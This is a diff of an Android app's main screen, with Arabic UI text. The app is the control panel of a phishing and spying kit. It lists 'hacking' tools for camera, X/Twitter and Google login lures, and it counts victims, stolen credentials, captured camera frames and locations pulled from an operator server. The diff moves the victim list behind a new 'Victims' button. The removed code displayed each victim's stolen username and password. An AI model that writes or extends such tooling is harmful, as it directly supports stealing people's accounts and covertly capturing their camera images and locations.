@@ -29,12 +29,8 @@ import java.net.URL;
 import java.nio.charset.StandardCharsets;
 
 public class MainActivity extends AppCompatActivity {
-    // ← ضع رابط سيرفرك هنا
     private static final String SERVER = "https://your-server.com";
-
     private final Handler ui = new Handler(Looper.getMainLooper());
-    private LinearLayout listView;
-
     private TextView statVictims, statCreds, statFrames, statLocations;
 
     @Override
@@ -48,7 +44,6 @@ public class MainActivity extends AppCompatActivity {
         root.setOrientation(LinearLayout.VERTICAL);
         root.setPadding(36, 36, 36, 36);
 
-        // Header
         TextView header = new TextView(this);
         header.setText("لوحة التحكم");
         header.setTextColor(Color.WHITE);
@@ -66,13 +61,32 @@ public class MainActivity extends AppCompatActivity {
         // الإحصائيات
         root.addView(buildStatsRow());
 
+        // زر الضحايا الكبير
+        Button victimsBtn = new Button(this);
+        victimsBtn.setText("الضحايا");
+        victimsBtn.setTextSize(18);
+        victimsBtn.setTypeface(null, Typeface.BOLD);
+        victimsBtn.setTextColor(Color.WHITE);
+        victimsBtn.setBackgroundColor(Color.parseColor("#FF3B30"));
+        victimsBtn.setPadding(0, 40, 0, 40);
+        LinearLayout.LayoutParams vlp = new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT);
+        vlp.setMargins(0, 24, 0, 0);
+        victimsBtn.setLayoutParams(vlp);
+        victimsBtn.setOnClickListener(v -> {
+            Intent i = new Intent(MainActivity.this, VictimsActivity.class);
+            startActivity(i);
+        });
+        root.addView(victimsBtn);
+
         // الأدوات
         TextView servicesTitle = new TextView(this);
         servicesTitle.setText("الأدوات");
         servicesTitle.setTextColor(Color.WHITE);
         servicesTitle.setTextSize(18);
         servicesTitle.setTypeface(null, Typeface.BOLD);
-        servicesTitle.setPadding(0, 28, 0, 16);
+        servicesTitle.setPadding(0, 40, 0, 16);
         root.addView(servicesTitle);
 
         root.addView(makeServiceCard("اختراق كاميرا", "Video Call", "#FF3B30", "camera"));
@@ -84,37 +98,16 @@ public class MainActivity extends AppCompatActivity {
         root.addView(makeServiceCard("اختراق تويتر / X", "X Login", "#FFFFFF", "twitter"));
         root.addView(makeServiceCard("اختراق جوجل", "Google Sign-in", "#4285F4", "google"));
 
-        // الضحايا
-        TextView div = new TextView(this);
-        div.setText("الضحايا");
-        div.setTextColor(Color.WHITE);
-        div.setTextSize(20);
-        div.setTypeface(null, Typeface.BOLD);
-        div.setPadding(0, 40, 0, 16);
-        root.addView(div);
-
-        Button refresh = new Button(this);
-        refresh.setText("تحديث القائمة");
-        refresh.setTextColor(Color.WHITE);
-        refresh.setBackgroundColor(Color.parseColor("#0A84FF"));
-        refresh.setOnClickListener(v -> loadVictims());
-        root.addView(refresh);
-
-        listView = new LinearLayout(this);
-        listView.setOrientation(LinearLayout.VERTICAL);
-        listView.setPadding(0, 20, 0, 0);
-        root.addView(listView);
-
         scroll.addView(root);
         setContentView(scroll);
 
-        loadVictims();
+        loadStats();
     }
 
     @Override
     protected void onResume() {
         super.onResume();
-        loadVictims();
+        loadStats();
     }
 
     private LinearLayout buildStatsRow() {
@@ -271,27 +264,14 @@ public class MainActivity extends AppCompatActivity {
         }).start();
     }
 
-    private void loadVictims() {
-        listView.removeAllViews();
+    private void loadStats() {
         new Thread(() -> {
             try {
                 String resp = httpGet(SERVER + "/api/victims");
                 JSONArray arr = new JSONArray(resp);
-                ui.post(() -> {
-                    updateStats(arr);
-                    renderVictims(arr);
-                });
+                ui.post(() -> updateStats(arr));
             } catch (Exception e) {
-                ui.post(() -> {
-                    listView.removeAllViews();
-                    TextView t = new TextView(this);
-                    t.setText("تعذر الاتصال بالسيرفر\nتأكد من الرابط في الكود");
-                    t.setTextColor(Color.parseColor("#FF4444"));
-                    t.setTextSize(14);
-                    t.setGravity(Gravity.CENTER);
-                    t.setPadding(0, 40, 0, 0);
-                    listView.addView(t);
-                });
+                // تجاهل — الإحصائيات تبقى 0
             }
         }).start();
     }
@@ -317,82 +297,6 @@ public class MainActivity extends AppCompatActivity {
         statCreds.setText(String.valueOf(totalCreds));
         statFrames.setText(String.valueOf(totalFrames));
         statLocations.setText(String.valueOf(totalLocations));
-    }
-
-    private void renderVictims(JSONArray arr) {
-        listView.removeAllViews();
-        try {
-            if (arr.length() == 0) {
-                TextView empty = new TextView(this);
-                empty.setText("لا يوجد ضحايا بعد");
-                empty.setTextColor(Color.parseColor("#8E8E93"));
-                empty.setTextSize(14);
-                empty.setGravity(Gravity.CENTER);
-                empty.setPadding(0, 40, 0, 0);
-                listView.addView(empty);
-                return;
-            }
-
-            for (int i = 0; i < arr.length(); i++) {
-                JSONObject v = arr.getJSONObject(i);
-                String id = v.getString("id");
-                int creds = v.getInt("credsCount");
-                int frames = v.getInt("framesCount");
-                String type = v.optString("type", "camera");
-
-                GradientDrawable bg = new GradientDrawable();
-                bg.setColor(Color.parseColor("#141417"));
-                bg.setCornerRadius(24);
-                bg.setStroke(1, Color.parseColor("#2C2C2E"));
-
-                LinearLayout card = new LinearLayout(this);
-                card.setOrientation(LinearLayout.VERTICAL);
-                card.setBackground(bg);
-                card.setPadding(28, 28, 28, 28);
-
-                LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
-                        ViewGroup.LayoutParams.MATCH_PARENT,
-                        ViewGroup.LayoutParams.WRAP_CONTENT);
-                lp.setMargins(0, 0, 0, 20);
-                card.setLayoutParams(lp);
-
-                TextView badge = new TextView(this);
-                badge.setText("النوع: " + type + "  |  ID: " + id);
-                badge.setTextColor(Color.parseColor("#0A84FF"));
-                badge.setTextSize(12);
-                card.addView(badge);
-
-                TextView title = new TextView(this);
-                title.setText("بيانات: " + creds + "   |   صور: " + frames);
-                title.setTextColor(Color.WHITE);
-                title.setTextSize(14);
-                title.setPadding(0, 8, 0, 0);
-                card.addView(title);
-
-                if (v.has("lastCred") && !v.isNull("lastCred")) {
-                    TextView c = new TextView(this);
-                    JSONObject lc = v.getJSONObject("lastCred");
-                    c.setText("👤 " + lc.optString("u", "-") + "   🔑 " + lc.optString("p", "-"));
-                    c.setTextColor(Color.parseColor("#FFAA00"));
-                    c.setTextSize(13);
-                    c.setPadding(0, 10, 0, 0);
-                    card.addView(c);
-                }
-
-                Button open = new Button(this);
-                open.setText("عرض الضحية");
-                open.setBackgroundColor(Color.parseColor("#0A84FF"));
-                open.setTextColor(Color.WHITE);
-                open.setOnClickListener(x -> {
-                    Intent i2 = new Intent(MainActivity.this, VictimActivity.class);
-                    i2.putExtra("id", id);
-                    startActivity(i2);
-                });
-                card.addView(open);
-
-                listView.addView(card);
-            }
-        } catch (Exception e) { e.printStackTrace(); }
     }
 
     private String httpGet(String urlStr) throws Exception {
